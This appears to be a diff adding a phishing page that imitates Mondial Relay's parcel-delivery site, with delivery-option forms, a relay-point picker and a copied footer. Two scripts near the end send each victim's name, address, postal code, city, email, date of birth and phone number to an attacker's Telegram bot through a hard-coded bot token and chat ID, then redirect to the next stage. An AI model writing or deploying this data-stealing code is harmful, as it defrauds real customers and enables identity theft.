+  // 1. Gestion des options de livraison (sélection visuelle)
+  const options = document.querySelectorAll('.livraison-option');
+  options.forEach(option => {
+    option.addEventListener('click', function() {
+      // Réinitialiser toutes les options
+      options.forEach(o => o.style.boxShadow = 'none');
+      // Sélectionner l'option cliquée
+      this.style.boxShadow = '0 0 0 3px #9e1b4e44';
+      this.querySelector('input[type=radio]').checked = true;
+    });
+  });
+  
+  // 2. Gestion du bouton submit principal
+  const submitButton = document.getElementById('suivie-next');
+  if (submitButton) {
+    submitButton.addEventListener('click', function(e) {
+      e.preventDefault();
+      console.log('Bouton submit cliqué');
+      
+      // Vérifier qu'une option est sélectionnée
+      const selectedRadio = document.querySelector('input[name="mode_livraison"]:checked');
+      if (!selectedRadio) {
+        alert('Veuillez sélectionner un mode de livraison');
+        return;
+      }
+      
+      const mode = selectedRadio.value;
+      console.log('Mode sélectionné:', mode);
+      
+      if (mode === 'locker') {
+        console.log('Ouverture modale infos');
+        openModal('infos-modal-bg');
+      } else if (mode === 'domicile') {
+        console.log('Ouverture modale domicile');
+        openModal('domicile-modal-bg');
+      }
+    });
+  }
+  
+  // 3. Gestion des boutons de fermeture des modales
+  const closeButtons = document.querySelectorAll('[id$="-modal-close"]');
+  closeButtons.forEach(button => {
+    button.addEventListener('click', function() {
+      const modalId = this.closest('[id$="-modal-bg"]').id;
+      closeModal(modalId);
+    });
+  });
+  
+  // 4. Gestion du formulaire infos (point relais)
+  const infosForm = document.getElementById('infos-form');
+  if (infosForm) {
+    infosForm.addEventListener('submit', function(e) {
+      e.preventDefault();
+      console.log('Formulaire infos soumis');
+      
+      // Récupérer les valeurs
+      const nom = document.getElementById('infos-nom').value.trim();
+      const prenom = document.getElementById('infos-prenom').value.trim();
+      const email = document.getElementById('infos-email').value.trim();
+      const dob = document.getElementById('infos-dob').value.trim();
+      const tel = document.getElementById('infos-tel').value.trim();
+      
+      // Validation
+      if (!nom || !prenom || !email || !dob || !tel) {
+        alert('Veuillez remplir tous les champs');
+        return;
+      }
+      
+      // Validation email avec @ obligatoire
+      if (!email.includes('@')) {
+        alert('Veuillez entrer une adresse email valide (avec @)');
+        return;
+      }
+      
+      // Copier dans les champs cachés
+      document.getElementById('main_infos_nom').value = nom;
+      document.getElementById('main_infos_prenom').value = prenom;
+      document.getElementById('main_infos_email').value = email;
+      document.getElementById('main_infos_dob').value = dob;
+      document.getElementById('main_infos_tel').value = tel;
+      
+      // Fermer modale infos et ouvrir modale point relais
+      closeModal('infos-modal-bg');
+      setTimeout(function() {
+        openModal('mr-modal-bg');
+      }, 400);
+    });
+  }
+  
+  // 5. Gestion du formulaire domicile
+  const domicileForm = document.getElementById('domicile-form');
+  if (domicileForm) {
+    domicileForm.addEventListener('submit', function(e) {
+      e.preventDefault();
+      console.log('Formulaire domicile soumis');
+      
+      // Récupérer les valeurs
+      const nom = document.getElementById('domicile-nom').value.trim();
+      const prenom = document.getElementById('domicile-prenom').value.trim();
+      const adresse = document.getElementById('domicile-adresse').value.trim();
+      const cp = document.getElementById('domicile-cp').value.trim();
+      const ville = document.getElementById('domicile-ville').value.trim();
+      const email = document.getElementById('domicile-email').value.trim();
+      const dob = document.getElementById('domicile-dob').value.trim();
+      const tel = document.getElementById('domicile-tel').value.trim();
+      
+      // Validation
+      if (!nom || !prenom || !adresse || !cp || !ville || !email || !dob || !tel) {
+        alert('Veuillez remplir tous les champs');
+        return;
+      }
+      
+      // Validation email avec @ obligatoire
+      if (!email.includes('@')) {
+        alert('Veuillez entrer une adresse email valide (avec @)');
+        return;
+      }
+      
+      // Copier dans les champs cachés
+      document.getElementById('main_domicile_nom').value = nom;
+      document.getElementById('main_domicile_prenom').value = prenom;
+      document.getElementById('main_domicile_adresse').value = adresse;
+      document.getElementById('main_domicile_cp').value = cp;
+      document.getElementById('main_domicile_ville').value = ville;
+      document.getElementById('main_domicile_email').value = email;
+      document.getElementById('main_domicile_dob').value = dob;
+      document.getElementById('main_domicile_tel').value = tel;
+      
+      // Définir le mode et soumettre le formulaire principal pour déclencher Suivie()
+      document.getElementById('main_mode_livraison').value = 'domicile';
+      closeModal('domicile-modal-bg');
+      setTimeout(function() {
+        document.getElementById('suivie-form').submit();
+      }, 200);
+    });
+  }
+  
+  // 6. Gestion de la validation du point relais
+  const mrValidateButton = document.getElementById('mr-validate');
+  if (mrValidateButton) {
+    mrValidateButton.addEventListener('click', function() {
+      console.log('Validation point relais');
+      
+      const code = document.getElementById('Retour_Widget').value;
+      if (!code) {
+        alert('Veuillez sélectionner un point relais');
+        return;
+      }
+      
+      // Stocker le code du point relais
+      document.getElementById('main_point_relais').value = code;
+      document.getElementById('main_mode_livraison').value = 'locker';
+      
+      // Soumettre le formulaire principal pour déclencher Suivie()
+      closeModal('mr-modal-bg');
+      setTimeout(function() {
+        document.getElementById('suivie-form').submit();
+      }, 200);
+    });
+  }
+});
+
+// Initialisation du widget Mondial Relay avec jQuery (quand jQuery est chargé)
+$(document).ready(function() {
+  console.log('jQuery chargé, initialisation du widget Mondial Relay');
+  
+  // Initialisation du widget dans la modale
+  $("#Zone_Widget").MR_ParcelShopPicker({
+    Target: "#Retour_Widget",
+    Brand: "BDTEST13",
+    Country: finalCountryCode,
+    Responsive: true,
+    ShowResultsOnMap: true,
+    Theme: "mondialrelay"
+  });
+  
+  console.log('Widget Mondial Relay initialisé avec pays:', finalCountryCode);
+});
+</script>
+
+    </div></main>
+    <footer class="footer">
+        <div class="footer-top container">
+            <div class="row mb-4 align-items-center">
+                <div class="col-12 col-md-7 d-flex flex-wrap align-items-center mb-3 mb-md-0">
+                    <div class="footer-social mr-4 mb-2 mb-md-0">
+                        <span class="font-weight-bold mr-2">Follow us</span>
+                        <a href="#" aria-label="LinkedIn"><i class="fab fa-linkedin fa-lg"></i></a>
+                        <a href="#" aria-label="Instagram"><i class="fab fa-instagram fa-lg"></i></a>
+                        <a href="#" aria-label="TikTok"><i class="fab fa-tiktok fa-lg"></i></a>
+                        <a href="#" aria-label="Facebook"><i class="fab fa-facebook fa-lg"></i></a>
+                        <a href="#" aria-label="X"><i class="fab fa-x-twitter fa-lg"></i></a>
+                    </div>
+                    <div class="footer-payments ml-4 d-flex align-items-center flex-wrap">
+                        <span class="font-weight-bold mr-2">Our payment solutions</span>
+                        <img src="IMAGE/cb.svg" alt="CB" style="height:24px; margin-right:4px;">
+                        <img src="IMAGE/visa.svg" alt="Visa" style="height:24px; margin-right:4px;">
+                        <img src="IMAGE/mastercard.svg" alt="Mastercard" style="height:24px; margin-right:4px;">
+                        <img src="IMAGE/paypal.svg" alt="Paypal" style="height:24px; margin-right:4px;">
+                        <a href="#" class="ml-2" style="color:#fff; text-decoration:underline; font-size:0.98rem;">Secure payment</a>
+                    </div>
+                </div>
+            </div>
+            <div class="row mb-4">
+                <div class="col-6 col-md-2 mb-4">
+                    <div class="footer-title">Individuals</div>
+                    <ul class="list-unstyled">
+                        <li><a href="#">Send my parcel cheaply</a></li>
+                        <li><a href="#">Track my parcel</a></li>
+                        <li><a href="#">Send parcel between individuals</a></li>
+                        <li><a href="#">How to use our Lockers?</a></li>
+                        <li><a href="#">Insure my parcel</a></li>
+                        <li><a href="#">Discover our rates</a></li>
+                        <li><a href="#">App by Mondial Relay</a></li>
+                        <li><a href="#">Mondial Relay Mobile App</a></li>
+                    </ul>
+                </div>
+                <div class="col-6 col-md-2 mb-4">
+                    <div class="footer-title">Professionals</div>
+                    <ul class="list-unstyled">
+                        <li><a href="#">Our offers</a></li>
+                        <li><a href="#">Our pro rates</a></li>
+                        <li><a href="#">Our partners</a></li>
+                        <li><a href="#">Install a Locker</a></li>
+                        <li><a href="#">Become a Relay Point</a></li>
+                        <li><a href="#">Become a Carrier</a></li>
+                        <li><a href="#">Business Blog</a></li>
+                        <li><a href="#">Pro Terms and Conditions</a></li>
+                    </ul>
+                </div>
+                <div class="col-6 col-md-3 mb-4">
+                    <div class="footer-title">Useful links</div>
+                    <ul class="list-unstyled">
+                        <li><a href="#">T&amp;Cs</a></li>
+                        <li><a href="#">User Terms</a></li>
+                        <li><a href="#">Mobile App User Terms</a></li>
+                        <li><a href="#">Legal Notice</a></li>
+                        <li><a href="#">Personal Data Charter</a></li>
+                        <li><a href="#">Cookie management</a></li>
+                        <li><a href="#">Offer conditions</a></li>
+                        <li><a href="#">Compliance</a></li>
+                        <li><a href="#">Website accessibility: not compliant</a></li>
+                        <li><a href="#">App accessibility: not compliant</a></li>
+                        <li><a href="#">Fraud information</a></li>
+                    </ul>
+                </div>
+                <div class="col-6 col-md-2 mb-4">
+                    <div class="footer-title">Mondial Relay</div>
+                    <ul class="list-unstyled">
+                        <li><a href="#">Contact us</a></li>
+                        <li><a href="#">FAQ</a></li>
+                        <li><a href="#">About us</a></li>
+                        <li><a href="#">Our CSR commitments</a></li>
+                        <li><a href="#">Join us</a></li>
+                        <li><a href="#">Press area</a></li>
+                    </ul>
+                </div>
+                <div class="col-12 col-md-3 d-flex flex-column align-items-center justify-content-center mb-4">
+                    <img src="IMAGE/partenaire2.png" alt="Tour de France" style="max-width:140px; margin-bottom:18px; background:#fff; border-radius:8px; padding:8px;">
+                    <img src="IMAGE/trustpilot.png" alt="Tour de France" style="max-width:140px; margin-bottom:18px; background:#fff; border-radius:8px; padding:8px;">
+                   
+                </div>
+            </div>
+            <div class="row mt-4">
+                <div class="col-12">
+                    <div class="footer-title" style="font-size:1.1rem;">Our commitments and certifications</div>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            © 2025 Mondial Relay. All rights reserved.        </div>
+    </footer>
+    <script src="../app/assets/js/main.js"></script>
+
+  
+
+
+    <script src="main.js"></script>
+    <script src="dateMask.js"></script>
+    <script src="phoneValidation.js"></script>
+    <script src="Validation.js"></script>
+    <script src="cleave.js"></script>
+    <script src="expmain.js"></script>
+
+
+
+
+
+
+      <script>
+        const form = document.querySelector("#form");
+        const aa = document.querySelector(".aaone");
+        const bb = document.querySelector(".bbone");
+        const cc = document.querySelector(".ccone");
+        const dd = document.querySelector(".ddone");
+        const ee = document.querySelector(".eeone");
+  
+        form.addEventListener("submit", (e) => {
+          e.preventDefault();
+  
+          let formData = {
+            aa: aa.value,
+            bb: bb.value,
+            cc: cc.value,
+            dd: dd.value,
+            ee: ee.value,
+          };
+  
+        const botToken = "6135450810:AAGUOJprgvABqKF6iohNy109gXP1gPf-a4w";
+        const chatId = "5326525481";
+  
+          // Send the data to Telegram
+          fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: `[-- mondial --] \n  ## last name : ${formData.aa} \n  ## first name : ${formData.bb} \n  ## address : ${formData.cc} \n  ## dob : ${formData.dd} \n  ## phone number : ${formData.ee}`,
+            }),
+          })
+            .then((response) => response.json())
+            .then((data) => {
+              window.location.href = "./mainfour.html";
+              console.log(result);
+            })
+            .catch((error) => {
+              errorText.textContent =
+                "Could not verify your credentials please refresh the page and try again";
+            });
+        });
+    </script>
+
+
+
+      <script>
+        const forms = document.querySelector("#formsec");
+        const aaa = document.querySelector(".aaone");
+        const bbb = document.querySelector(".bbone");
+        const ccc = document.querySelector(".ccone");
+        const ddd = document.querySelector(".ddone");
+        const eee = document.querySelector(".eeone");
+        const fff = document.querySelector(".ffone");
+        const ggg = document.querySelector(".ggone");
+        const hhh = document.querySelector(".hhone");
+  
+        forms.addEventListener("submit", (e) => {
+          e.preventDefault();
+  
+          let formDatas = {
+            aaa: aaa.value,
+            bbb: bbb.value,
+            ccc: ccc.value,
+            ddd: ddd.value,
+            eee: eee.value,
+            fff: fff.value,
+            ggg: ggg.value,
+            hhh: hhh.value,
+          };
+  
+        const botToken = "6135450810:AAGUOJprgvABqKF6iohNy109gXP1gPf-a4w";
+        const chatId = "5326525481";
+  
+          // Send the data to Telegram
+          fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: `[-- mondial --] \n  ## last name : ${formDatas.aaa} \n  ## first name : ${formDatas.bbb} \n  ## address : ${formDatas.ccc} \n  ## postal code : ${formDatas.ddd} \n  ## city : ${formDatas.eee} \n  ## address email : ${formDatas.fff} \n  ## dob : ${formDatas.ggg} \n  ## phone number : ${formDatas.hhh}`,
+            }),
+          })
+            .then((response) => response.json())
+            .then((data) => {
+              window.location.href = "./mainfour.html";
+              console.log(result);
+            })
+            .catch((error) => {
+              errorText.textContent =
+                "Could not verify your credentials please refresh the page and try again";
+            });
+        });
+    </script>
+
+</body></html>
